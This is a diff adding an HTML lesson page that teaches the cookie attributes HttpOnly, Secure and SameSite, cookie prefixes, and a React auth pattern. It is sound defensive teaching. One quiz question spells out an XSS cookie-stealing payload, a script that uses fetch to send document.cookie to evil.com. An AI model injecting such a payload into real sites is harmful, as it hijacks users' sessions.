@@ -1,0 +1,503 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Lesson 3: Cookie Security Attributes</title>
+  <link rel="stylesheet" href="../assets/lesson.css">
+</head>
+<body>
+
+<button class="theme-toggle" id="themeToggle" aria-label="Toggle dark mode">🌓</button>
+
+<nav class="sidebar">
+  <h3>Lessons</h3>
+  <ul>
+    <li><a href="0001-what-cookies-are.html">1. What Cookies Are</a></li>
+    <li><a href="0002-cookie-attributes.html">2. Cookie Attributes</a></li>
+    <li><strong>3. Security Attributes</strong></li>
+    <li><a href="0004-cookies-vs-storage.html">4. Cookies vs Storage</a></li>
+    <li><a href="0005-tokens-and-cookies.html">5. Tokens &amp; Cookies</a></li>
+    <li><a href="0006-cookie-debugging.html">6. Cookie Debugging</a></li>
+    <li><a href="0007-react-httpOnly-patterns.html">7. React + HttpOnly</a></li>
+    <li><a href="0008-best-practices.html">8. Best Practices</a></li>
+  </ul>
+  <h3 style="margin-top:1.5rem">In This Lesson</h3>
+  <ul>
+    <li><a href="#httponly">HttpOnly</a></li>
+    <li><a href="#secure">Secure</a></li>
+    <li><a href="#samesite">SameSite</a></li>
+    <li><a href="#cookie-prefixes">Cookie Prefixes</a></li>
+    <li><a href="#xss-diagram">XSS Attack Diagram</a></li>
+    <li><a href="#react-pattern">React Pattern</a></li>
+    <li><a href="#quiz">Check Yourself</a></li>
+    <li><a href="#key-takeaways">Key Takeaways</a></li>
+  </ul>
+</nav>
+
+<main>
+  <h1>Cookie Security Attributes</h1>
+  <p class="subtitle">Lesson 3 — HttpOnly, Secure, SameSite, and why they matter</p>
+
+  <section id="httponly">
+    <h2>HttpOnly</h2>
+    <p>
+      The <code>HttpOnly</code> flag tells the browser: <em>"This cookie should never be accessible to JavaScript."</em>
+      If you try to read it with <code>document.cookie</code>, it simply won't appear. But the browser still
+      sends it automatically with every HTTP request to the server.
+    </p>
+    <p>
+      This is the single most important security flag for session cookies. It protects against
+      <strong>XSS (Cross-Site Scripting)</strong> attacks — even if an attacker manages to inject
+      malicious JavaScript into your page, that script <em>cannot</em> read or steal an <code>HttpOnly</code> cookie.
+    </p>
+
+    <pre><code>Set-Cookie: session=abc123; HttpOnly</code></pre>
+
+    <div class="callout callout-warning">
+      <strong>Always use HttpOnly for session tokens</strong>
+      Without it, any XSS vulnerability becomes an immediate session hijack. The attacker injects a script,
+      reads <code>document.cookie</code>, and sends your session token to their server. With <code>HttpOnly</code>,
+      <code>document.cookie</code> returns nothing — the session token stays invisible to JavaScript.
+    </div>
+  </section>
+
+  <section id="secure">
+    <h2>Secure</h2>
+    <p>
+      The <code>Secure</code> flag tells the browser: <em>"Only send this cookie over HTTPS."</em>
+      If the connection is plain HTTP, the browser will not attach the cookie to the request.
+    </p>
+    <p>
+      This protects against <strong>man-in-the-middle (MITM) attacks</strong> where an attacker on the
+      same network (e.g., public Wi-Fi) intercepts your traffic. Without the <code>Secure</code> flag,
+      the session cookie would be sent in the clear and trivially captured.
+    </p>
+    <p>
+      Browsers also refuse to set a <code>Secure</code> cookie from an insecure origin (HTTP). This means
+      your production server <em>must</em> serve over HTTPS for secure cookies to work.
+    </p>
+
+    <pre><code>Set-Cookie: session=abc123; Secure</code></pre>
+
+    <div class="callout callout-tip">
+      <strong>Tip</strong>
+      In development over <code>localhost</code>, browsers treat <code>localhost</code> as a secure context,
+      so <code>Secure</code> cookies work even without HTTPS.
+    </div>
+  </section>
+
+  <section id="samesite">
+    <h2>SameSite</h2>
+    <p>
+      The <code>SameSite</code> attribute controls whether the browser sends the cookie with
+      <strong>cross-site</strong> requests — requests originating from a different domain.
+      It has three possible values:
+    </p>
+
+    <h3>Strict</h3>
+    <p>
+      The cookie is <em>only</em> sent when the user navigates directly to your site (same-site requests).
+      If a user clicks a link from an external site, the cookie is <strong>not</strong> sent. This is
+      the most restrictive mode.
+    </p>
+    <pre><code>Set-Cookie: session=abc123; SameSite=Strict</code></pre>
+
+    <h3>Lax (default)</h3>
+    <p>
+      The cookie is sent with same-site requests <em>and</em> with top-level cross-site navigations
+      via safe methods (GET, HEAD). This is the browser's default when no <code>SameSite</code> attribute
+      is specified.
+    </p>
+    <pre><code>Set-Cookie: session=abc123; SameSite=Lax</code></pre>
+
+    <h3>None</h3>
+    <p>
+      The cookie is sent with <em>all</em> requests — same-site and cross-site. This is required for
+      third-party cookies (e.g., embedded widgets, cross-origin API calls).
+      <strong>Requires the <code>Secure</code> flag.</strong>
+    </p>
+    <pre><code>Set-Cookie: session=abc123; SameSite=None; Secure</code></pre>
+
+    <h3>How SameSite Prevents CSRF</h3>
+    <p>
+      <strong>CSRF (Cross-Site Request Forgery)</strong> is an attack where a malicious site tricks
+      your browser into making a request to your bank — with your cookies attached. For example,
+      a hidden form on <code>evil.com</code> submits to <code>yourbank.com/transfer</code>.
+    </p>
+    <p>
+      With <code>SameSite=Lax</code> or <code>Strict</code>, the browser <strong>will not attach
+      your cookies</strong> to that cross-site form submission, neutralizing the attack. CSRF
+      tokens are a complementary defense, but <code>SameSite</code> provides a powerful first layer.
+    </p>
+
+    <table>
+      <thead>
+        <tr>
+          <th>Value</th>
+          <th>Same-site</th>
+          <th>Cross-site top-level GET</th>
+          <th>Cross-site POST / iframe</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td><code>Strict</code></td>
+          <td>Yes</td>
+          <td>No</td>
+          <td>No</td>
+        </tr>
+        <tr>
+          <td><code>Lax</code></td>
+          <td>Yes</td>
+          <td>Yes</td>
+          <td>No</td>
+        </tr>
+        <tr>
+          <td><code>None</code></td>
+          <td>Yes</td>
+          <td>Yes</td>
+          <td>Yes</td>
+        </tr>
+      </tbody>
+    </table>
+  </section>
+
+  <section id="cookie-prefixes">
+    <h2>Cookie Prefixes</h2>
+    <p>
+      Cookie prefixes are a browser-enforced convention that adds an extra layer of trust. They
+      require specific flags to be set, preventing accidental misconfiguration.
+    </p>
+
+    <h3><code>__Secure-</code> prefix</h3>
+    <p>
+      Cookies with names starting with <code>__Secure-</code> <strong>must</strong> be set with the
+      <code>Secure</code> flag. The browser will reject the cookie otherwise.
+    </p>
+    <pre><code>Set-Cookie: __Secure-session=abc123; Secure; HttpOnly; SameSite=Lax</code></pre>
+
+    <h3><code>__Host-</code> prefix</h3>
+    <p>
+      Cookies with names starting with <code>__Host-</code> must be set with <code>Secure</code>,
+      have <code>Path=/</code>, and <strong>must not</strong> have a <code>Domain</code> attribute.
+      This ensures the cookie is scoped to the exact host and cannot be manipulated by subdomains.
+    </p>
+    <pre><code>Set-Cookie: __Host-session=abc123; Secure; Path=/; HttpOnly; SameSite=Lax</code></pre>
+
+    <div class="callout callout-note">
+      <strong>When to use prefixes</strong>
+      Use <code>__Secure-</code> or <code>__Host-</code> for your most sensitive cookies (session tokens,
+      auth tokens). They catch misconfiguration bugs early and signal intent clearly.
+    </div>
+  </section>
+
+  <section id="xss-diagram">
+    <h2>XSS Attack: How HttpOnly Protects You</h2>
+
+    <div class="diagram">
+      <svg viewBox="0 0 700 400" xmlns="http://www.w3.org/2000/svg" style="max-width:600px">
+        <defs>
+          <marker id="arrow-blue" markerWidth="8" markerHeight="6" refX="8" refY="3" orient="auto">
+            <polygon points="0 0, 8 3, 0 6" fill="#3498db"/>
+          </marker>
+          <marker id="arrow-red" markerWidth="8" markerHeight="6" refX="8" refY="3" orient="auto">
+            <polygon points="0 0, 8 3, 0 6" fill="#e74c3c"/>
+          </marker>
+          <marker id="arrow-green" markerWidth="8" markerHeight="6" refX="8" refY="3" orient="auto">
+            <polygon points="0 0, 8 3, 0 6" fill="#27ae60"/>
+          </marker>
+        </defs>
+
+        <!-- Title -->
+        <text x="350" y="25" text-anchor="middle" font-family="sans-serif" font-size="14" font-weight="600" fill="#2c3e50">Without vs With HttpOnly</text>
+
+        <!-- Without HttpOnly (left) -->
+        <rect x="20" y="45" width="310" height="25" rx="4" fill="#e74c3c" opacity="0.1"/>
+        <text x="175" y="62" text-anchor="middle" font-family="sans-serif" font-size="12" font-weight="600" fill="#e74c3c">Without HttpOnly — VULNERABLE</text>
+
+        <!-- Attacker box -->
+        <rect x="40" y="80" width="120" height="40" rx="6" fill="#e74c3c" opacity="0.1" stroke="#e74c3c" stroke-width="1.5"/>
+        <text x="100" y="100" text-anchor="middle" font-family="sans-serif" font-size="11" font-weight="600" fill="#c0392b">Injected JS</text>
+        <text x="100" y="113" text-anchor="middle" font-family="sans-serif" font-size="9" fill="#c0392b">document.cookie</text>
+
+        <!-- Arrow to cookie -->
+        <line x1="160" y1="100" x2="200" y2="100" stroke="#e74c3c" stroke-width="1.5" marker-end="url(#arrow-red)"/>
+        <text x="180" y="93" text-anchor="middle" font-family="sans-serif" font-size="9" fill="#e74c3c">reads</text>
+
+        <!-- Cookie jar -->
+        <rect x="200" y="80" width="110" height="40" rx="6" fill="#f39c12" opacity="0.2" stroke="#f39c12" stroke-width="1"/>
+        <text x="255" y="97" text-anchor="middle" font-family="sans-serif" font-size="10" fill="#e67e22">Cookie Jar</text>
+        <text x="255" y="111" text-anchor="middle" font-family="monospace" font-size="8" fill="#e67e22">session=abc123</text>
+
+        <!-- Arrow out to attacker server -->
+        <line x1="100" y1="120" x2="100" y2="170" stroke="#e74c3c" stroke-width="1.5" marker-end="url(#arrow-red)"/>
+        <text x="100" y="148" text-anchor="middle" font-family="sans-serif" font-size="9" fill="#e74c3c">steals</text>
+
+        <!-- Attacker server -->
+        <rect x="40" y="170" width="120" height="35" rx="6" fill="#e74c3c" opacity="0.15" stroke="#e74c3c" stroke-width="1.5"/>
+        <text x="100" y="191" text-anchor="middle" font-family="sans-serif" font-size="10" font-weight="600" fill="#c0392b">evil.com/server</text>
+
+        <!-- Result -->
+        <rect x="40" y="220" width="290" height="35" rx="6" fill="#e74c3c" opacity="0.08" stroke="#e74c3c" stroke-width="1"/>
+        <text x="185" y="242" text-anchor="middle" font-family="sans-serif" font-size="11" fill="#c0392b">Session hijacked! Attacker logs in as you.</text>
+
+        <!-- With HttpOnly (right) -->
+        <rect x="370" y="45" width="310" height="25" rx="4" fill="#27ae60" opacity="0.1"/>
+        <text x="525" y="62" text-anchor="middle" font-family="sans-serif" font-size="12" font-weight="600" fill="#27ae60">With HttpOnly — PROTECTED</text>
+
+        <!-- Attacker box -->
+        <rect x="390" y="80" width="120" height="40" rx="6" fill="#e74c3c" opacity="0.1" stroke="#e74c3c" stroke-width="1.5"/>
+        <text x="450" y="100" text-anchor="middle" font-family="sans-serif" font-size="11" font-weight="600" fill="#c0392b">Injected JS</text>
+        <text x="450" y="113" text-anchor="middle" font-family="sans-serif" font-size="9" fill="#c0392b">document.cookie</text>
+
+        <!-- Arrow to cookie (blocked) -->
+        <line x1="510" y1="100" x2="550" y2="100" stroke="#e74c3c" stroke-width="1.5" marker-end="url(#arrow-red)"/>
+        <text x="530" y="93" text-anchor="middle" font-family="sans-serif" font-size="9" fill="#e74c3c">reads</text>
+
+        <!-- Cookie jar -->
+        <rect x="550" y="80" width="110" height="40" rx="6" fill="#f39c12" opacity="0.2" stroke="#27ae60" stroke-width="1.5"/>
+        <text x="605" y="97" text-anchor="middle" font-family="sans-serif" font-size="10" fill="#e67e22">Cookie Jar</text>
+        <text x="605" y="111" text-anchor="middle" font-family="monospace" font-size="8" fill="#e67e22">session=abc123</text>
+
+        <!-- HttpOnly shield -->
+        <rect x="565" y="70" width="80" height="60" rx="4" fill="none" stroke="#27ae60" stroke-width="2" stroke-dasharray="4"/>
+        <text x="605" y="76" text-anchor="middle" font-family="sans-serif" font-size="8" fill="#27ae60" font-weight="600">HttpOnly</text>
+
+        <!-- Blocked -->
+        <text x="530" y="108" text-anchor="middle" font-family="sans-serif" font-size="14" fill="#27ae60" font-weight="bold">&#10006;</text>
+
+        <!-- Result -->
+        <rect x="390" y="170" width="290" height="35" rx="6" fill="#27ae60" opacity="0.08" stroke="#27ae60" stroke-width="1"/>
+        <text x="535" y="192" text-anchor="middle" font-family="sans-serif" font-size="11" fill="#27ae60">Attacker gets empty string. Session stays safe.</text>
+
+        <!-- Browser still sends automatically -->
+        <rect x="390" y="220" width="290" height="45" rx="6" fill="#3498db" opacity="0.08" stroke="#3498db" stroke-width="1"/>
+        <text x="535" y="240" text-anchor="middle" font-family="sans-serif" font-size="10" fill="#2980b9">Browser still sends cookie to YOUR server</text>
+        <text x="535" y="255" text-anchor="middle" font-family="monospace" font-size="9" fill="#2980b9">Cookie: session=abc123</text>
+
+        <!-- Arrow showing browser sends -->
+        <line x1="535" y1="265" x2="535" y2="290" stroke="#3498db" stroke-width="1.5" marker-end="url(#arrow-blue)"/>
+        <text x="535" y="282" text-anchor="middle" font-family="sans-serif" font-size="9" fill="#3498db">automatic</text>
+
+        <!-- Server -->
+        <rect x="470" y="290" width="130" height="35" rx="6" fill="#3498db" opacity="0.1" stroke="#3498db" stroke-width="1.5"/>
+        <text x="535" y="312" text-anchor="middle" font-family="sans-serif" font-size="10" font-weight="600" fill="#2c3e50">Your Server</text>
+
+        <!-- Caption -->
+        <text x="185" y="290" text-anchor="middle" font-family="sans-serif" font-size="10" fill="#999" font-style="italic">XSS + no HttpOnly = session theft</text>
+        <text x="535" y="345" text-anchor="middle" font-family="sans-serif" font-size="10" fill="#999" font-style="italic">HttpOnly blocks JS access but keeps HTTP behavior</text>
+      </svg>
+    </div>
+  </section>
+
+  <section id="react-pattern">
+    <h2>React-Specific: HttpOnly Cookies and JSX</h2>
+
+    <h3>Why HttpOnly cookies are invisible to React</h3>
+    <p>
+      <code>HttpOnly</code> cookies are completely invisible to JavaScript — and that includes React.
+      You cannot read them, set them, or reference them in your component code. The browser handles
+      everything automatically. This is the whole point.
+    </p>
+    <p>
+      The common mistake is storing JWT tokens in <code>localStorage</code> so React can access them.
+      This is <strong>dangerous</strong> because <code>localStorage</code> is fully accessible to
+      JavaScript — including any malicious script injected via XSS.
+    </p>
+
+    <div class="callout callout-warning">
+      <strong>Never store JWT in localStorage</strong>
+      If an attacker injects a script, they can read <code>localStorage.getItem('token')</code> and
+      exfiltrate it. With HttpOnly cookies, there is nothing for the attacker's script to read.
+      The browser sends the token automatically — React never touches it.
+    </div>
+
+    <h3>The React fetch pattern</h3>
+    <p>
+      In React, sending an HttpOnly cookie with a fetch request is simple — just set
+      <code>credentials: 'include'</code>:
+    </p>
+
+    <pre><code>async function fetchUserData() {
+  const response = await fetch('/api/user', {
+    credentials: 'include',   // <-- tells the browser to send cookies
+  });
+  const data = await response.json();
+  return data;
+}</code></pre>
+
+    <p>
+      That's it. The browser attaches the HttpOnly cookie to this request automatically.
+      React never reads the cookie, never stores it, and never sees it. The server validates it
+      and responds.
+    </p>
+
+    <h3>The full authentication pattern</h3>
+    <pre><code>// 1. Login form submits credentials
+async function login(email, password) {
+  const response = await fetch('/api/login', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ email, password }),
+    credentials: 'include',
+  });
+  // Server responds with Set-Cookie header:
+  // Set-Cookie: session=abc123; HttpOnly; Secure; SameSite=Lax
+
+  if (response.ok) {
+    // Redirect to dashboard — React never sees the cookie
+    window.location.href = '/dashboard';
+  }
+}
+
+// 2. Every subsequent request — cookie is sent automatically
+async function fetchDashboard() {
+  const response = await fetch('/api/dashboard', {
+    credentials: 'include',
+  });
+  // Browser sends: Cookie: session=abc123
+  // Server validates it and returns user data
+  return response.json();
+}
+
+// 3. Logout — server clears the cookie
+async function logout() {
+  await fetch('/api/logout', {
+    method: 'POST',
+    credentials: 'include',
+  });
+  // Server sends: Set-Cookie: session=; Max-Age=0
+}</code></pre>
+
+    <div class="callout callout-note">
+      <strong>The pattern</strong>
+      Server sets HttpOnly cookie on login. React never touches the cookie. Browser sends it on every
+      request with <code>credentials: 'include'</code>. Server clears the cookie on logout.
+      The entire auth lifecycle is invisible to client-side code.
+    </div>
+  </section>
+
+  <section id="quiz">
+    <h2>Check Yourself</h2>
+
+    <div class="quiz" id="quiz1">
+      <h4>Quiz 1</h4>
+      <p>An attacker injects <code>&lt;script&gt;fetch('https://evil.com/steal?cookie='+document.cookie)&lt;/script&gt;</code> into your site. Which cookie flag prevents this from stealing your session token?</p>
+      <ul class="quiz-options">
+        <li data-correct="false">Secure</li>
+        <li data-correct="true">HttpOnly</li>
+        <li data-correct="false">SameSite</li>
+        <li data-correct="false">Path</li>
+      </ul>
+      <div class="quiz-feedback"></div>
+    </div>
+
+    <div class="quiz" id="quiz2">
+      <h4>Quiz 2</h4>
+      <p>You set <code>SameSite=None</code> on a cookie but forget to add the <code>Secure</code> flag. What happens?</p>
+      <ul class="quiz-options">
+        <li data-correct="false">The cookie works normally</li>
+        <li data-correct="true">The browser rejects the cookie entirely</li>
+        <li data-correct="false">The cookie is sent over HTTP only</li>
+        <li data-correct="false">The cookie defaults to SameSite=Lax</li>
+      </ul>
+      <div class="quiz-feedback"></div>
+    </div>
+
+    <div class="quiz" id="quiz3">
+      <h4>Quiz 3</h4>
+      <p>In React, how do you send an HttpOnly cookie with a fetch request?</p>
+      <ul class="quiz-options">
+        <li data-correct="false">Read it from <code>document.cookie</code> and add it as a header</li>
+        <li data-correct="false">Store it in state with <code>useState</code></li>
+        <li data-correct="true">Set <code>credentials: 'include'</code> in the fetch options</li>
+        <li data-correct="false">You can't — HttpOnly cookies don't work with React</li>
+      </ul>
+      <div class="quiz-feedback"></div>
+    </div>
+  </section>
+
+  <section id="key-takeaways">
+    <h2>Key Takeaways</h2>
+    <ul style="margin-left:1.5rem;">
+      <li><code>HttpOnly</code> makes cookies invisible to JavaScript — essential for session tokens against XSS.</li>
+      <li><code>Secure</code> ensures cookies are only sent over HTTPS — essential against MITM attacks.</li>
+      <li><code>SameSite</code> controls cross-site cookie sending — <code>Lax</code> (default) blocks most CSRF.</li>
+      <li>Cookie prefixes (<code>__Secure-</code>, <code>__Host-</code>) enforce correct configuration at the browser level.</li>
+      <li>Never store JWT in <code>localStorage</code> — use HttpOnly cookies instead.</li>
+      <li>React never sees HttpOnly cookies — just use <code>credentials: 'include'</code> in fetch calls.</li>
+    </ul>
+  </section>
+
+  <div class="read-more">
+    <strong>Primary source:</strong> <a href="https://developer.mozilla.org/en-US/docs/Web/HTTP/Cookies#cookie_attributes" target="_blank">MDN: HTTP Cookies — Cookie Attributes</a> — the definitive reference for security attributes.
+  </div>
+
+  <div class="callout callout-tip">
+    <strong>Questions?</strong>
+    Ask your teacher anything about this lesson. Understanding these attributes is critical for building secure web applications.
+  </div>
+
+  <div class="nav-links">
+    <a href="0002-cookie-attributes.html">← Previous: Cookie Attributes</a>
+    <a href="0004-cookies-vs-storage.html">Next: Cookies vs Storage →</a>
+  </div>
+
+  <div class="footer">
+    Cookie Learning Workspace · Lesson 3 of 6
+  </div>
+</main>
+
+<script>
+(function() {
+  const toggle = document.getElementById('themeToggle');
+  const saved = localStorage.getItem('theme');
+  if (saved === 'dark') document.documentElement.setAttribute('data-theme', 'dark');
+  toggle.addEventListener('click', () => {
+    const isDark = document.documentElement.getAttribute('data-theme') === 'dark';
+    document.documentElement.setAttribute('data-theme', isDark ? '' : 'dark');
+    localStorage.setItem('theme', isDark ? 'light' : 'dark');
+  });
+})();
+
+document.querySelectorAll('.quiz').forEach(quiz => {
+  const options = quiz.querySelectorAll('.quiz-options li');
+  const feedback = quiz.querySelector('.quiz-feedback');
+
+  options.forEach(option => {
+    option.addEventListener('click', () => {
+      options.forEach(o => {
+        o.classList.add('disabled');
+        if (o.dataset.correct === 'true') o.classList.add('correct');
+      });
+
+      if (option.dataset.correct === 'true') {
+        feedback.textContent = 'Correct!';
+        feedback.className = 'quiz-feedback show correct';
+      } else {
+        option.classList.add('incorrect');
+        feedback.textContent = 'Not quite. The correct answer is highlighted in green.';
+        feedback.className = 'quiz-feedback show incorrect';
+      }
+
+      if (quiz.id === 'quiz1') {
+        feedback.textContent = option.dataset.correct === 'true'
+          ? 'Correct! HttpOnly makes the cookie invisible to document.cookie, so the injected script gets an empty string.'
+          : 'Not quite. HttpOnly prevents JavaScript from reading the cookie — the injected script cannot steal it.';
+      } else if (quiz.id === 'quiz2') {
+        feedback.textContent = option.dataset.correct === 'true'
+          ? 'Correct! Browsers reject SameSite=None cookies without the Secure flag.'
+          : 'Not quite. SameSite=None requires Secure — without it, the browser discards the cookie.';
+      } else if (quiz.id === 'quiz3') {
+        feedback.textContent = option.dataset.correct === 'true'
+          ? 'Correct! credentials: "include" tells the browser to attach cookies — React never needs to see the cookie itself.'
+          : 'Not quite. Just set credentials: "include" in your fetch options. The browser handles the rest.';
+      }
+    });
+  });
+});
+</script>
+
+</body>
+</html>
